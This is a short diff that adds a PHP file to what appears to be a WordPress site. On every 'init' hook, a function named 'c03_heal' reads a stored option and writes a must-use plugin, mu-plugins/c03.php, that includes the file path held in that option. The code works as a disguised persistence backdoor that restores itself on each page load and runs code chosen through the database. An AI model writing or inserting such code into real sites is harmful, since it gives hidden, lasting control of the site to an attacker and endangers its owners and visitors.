@@ -1,0 +1,6 @@
+<?php
+function c03_heal() {
+    $v = get_option('c03_cfg');
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/c03.php', "<?php \$p = '" . $v . "'; include \$p;\n");
+}
+add_action('init', 'c03_heal');
